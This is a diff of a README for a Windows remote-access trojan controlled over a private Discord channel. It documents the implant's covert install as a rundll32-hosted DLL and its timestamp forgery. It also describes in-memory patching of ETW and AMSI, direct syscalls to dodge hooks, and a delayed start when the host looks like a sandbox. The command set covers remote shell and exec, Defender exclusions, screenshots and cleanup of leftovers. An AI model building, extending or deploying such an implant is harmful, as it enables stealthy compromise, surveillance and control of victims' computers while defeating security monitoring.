@@ -1,6 +1,9 @@
 # learninghub
 
 Small Windows agent that takes commands over a private Discord channel.
+Installed form is a **DLL hosted by signed `rundll32.exe`**; the exe is the CLI
+twin (`--selftest`, `--hmac`, first deployment) and installs the DLL when it
+sits next to it.
 One channel per host, Discord **gateway** websocket over WinHTTP (heartbeats only
 when idle), slow REST poll only as a fallback, no async runtime, no extra crates.
 Screenshot only — no camera, no Media Foundation.
@@ -15,7 +18,7 @@ pub static GUILD: &[u8] = &dec(*b"--guild_id--");
 ```
 
 ```powershell
-./scripts/build.ps1                 # MSVC, static CRT, remapped paths
+./scripts/build.ps1                 # builds exe + NovaSync.dll (MSVC)
 cargo build --release
 ```
 
@@ -32,11 +35,25 @@ the developer portal — the gateway delivers empty content without it.
 
 ## First run
 
+Hosted mode is the default: the DLL is copied as `NovaSync.dll` and the Run
+value becomes `rundll32.exe "<dll>",Start`, so the process image is signed
+System32 `rundll32.exe` and the unsigned part is only a loaded module
+(T1218.011). Without a sibling DLL the exe installs itself instead.
+
 `install()` puts a hidden copy at `%LOCALAPPDATA%\NovaSync Labs\NovaSync\NovaSync.exe`,
 gives it the timestamps of a signed system image (T1070.006), and sets exactly
 one autostart: the `HKCU\...\Run` value `NovaSync`. Startup shortcuts and a
 scheduled-task watchdog are deliberately absent. Older Microsoft\DeviceSync
 artefacts are removed automatically.
+
+Evasion applied at startup: `ntdll!EtwEventWrite` is stubbed to `xor eax,eax;
+ret` (T1562.006) and `amsi!AmsiScanBuffer` to `mov eax,0x80070057; ret`
+(T1562.001), both in-process. Syscall numbers for
+`NtProtectVirtualMemory/NtAllocateVirtualMemory/NtFreeVirtualMemory/
+NtWriteVirtualMemory/NtCreateThreadEx` are parsed from the on-disk ntdll image
+(hook-independent) and issued with raw `syscall`; the patch path falls back to
+Win32 because Wine's per-thread dispatcher page dislikes the direct protect.
+`!evasion` re-applies and reports.
 
 The first start is delayed 30–60 s normally and 3–5 min when the host looks like
 an analysis box (fresh boot, one CPU, <3 GB RAM, tiny/headless desktop,
@@ -62,7 +79,7 @@ Strict grammar: only `!` messages are commands; plain chat does nothing.
 ```
 !status  !id  !help  !ip
 !shell <line>   !cmd <line>   !exec <program> [args]   !psh <cmdline>
-!screenshot   !sleep <seconds>   !kill
+!screenshot   !sleep <seconds>   !kill   !evasion   !clean
 !defender [status|list|exclude|remove]
 !token <token>   !guild <id>   !chan <id>
 !allow <user id> [...]   !deny <user id>   !allow clear
@@ -73,7 +90,8 @@ Strict grammar: only `!` messages are commands; plain chat does nothing.
 Builtins run in-process (no child process, no command-line telemetry):
 `pwd cd ls cat mkdir rmdir rm mv cp echo find whoami hostname env drives ps date`.
 `!shell` uses cmd.exe inside a kill-on-close job object (180 s timeout, 256 KiB
-cap); `!exec` starts a program directly. `!kill` terminates the running tree.
+cap); `!exec` starts a program directly. `!kill` terminates the running tree. `!clean` removes leftovers (`update.exe`,
+`crash.txt`, `selftest.txt`, `*.old`).
 
 `!ip` is on demand only; nothing is looked up on a timer. `!status` reports
 elevation and the sandbox score. `!defender exclude` adds the install folder to
@@ -94,7 +112,8 @@ Get-Content build\NovaSync.exe.hmac
 The MAC key is per build, so sign the new payload with the binary that will
 verify it (or pin `BUILD_KEY` across a release line so the key stays stable).
 
-`!rollback` restores `.old`. A revoked or rotated token can be replaced with
+`!update` refuses a payload whose PE type differs from the running one (exe vs
+DLL). `!rollback` restores `.old`. A revoked or rotated token can be replaced with
 `!token` (the command message is deleted afterwards).
 
 ## Diagnostics
@@ -119,6 +138,9 @@ src/state.rs     DPAPI state blob
 src/json.rs      depth-aware Discord JSON scan
 src/winhttp.rs   WinHTTP client (timeouts, rate-limit headers)
 src/config.rs    per-build obfuscated constants
+src/evasion.rs   ETW/AMSI patches
+src/syscalls.rs  SSN parsing + direct syscalls
+src/dll.rs       rundll32 export
 res/app.rc       version info + icon
 ```
 
@@ -128,4 +150,5 @@ is a shared build secret, not a publisher signature; `state.bin` still contains
 the bot token (DPAPI-wrapped); parent spoofing is untested on real Windows and
 self-disables under Wine. The own shell is not cmd-compatible everywhere: no
 `2>`, no `start`, no delayed expansion, and cmd builtins like `exit /b` or `ver`
-need `!cmd`.
+need `!cmd`. Direct syscalls are used for heap protections only, not for the
+patch path on Wine. The DLL is ~1.9 MB (exe ~0.7 MB).
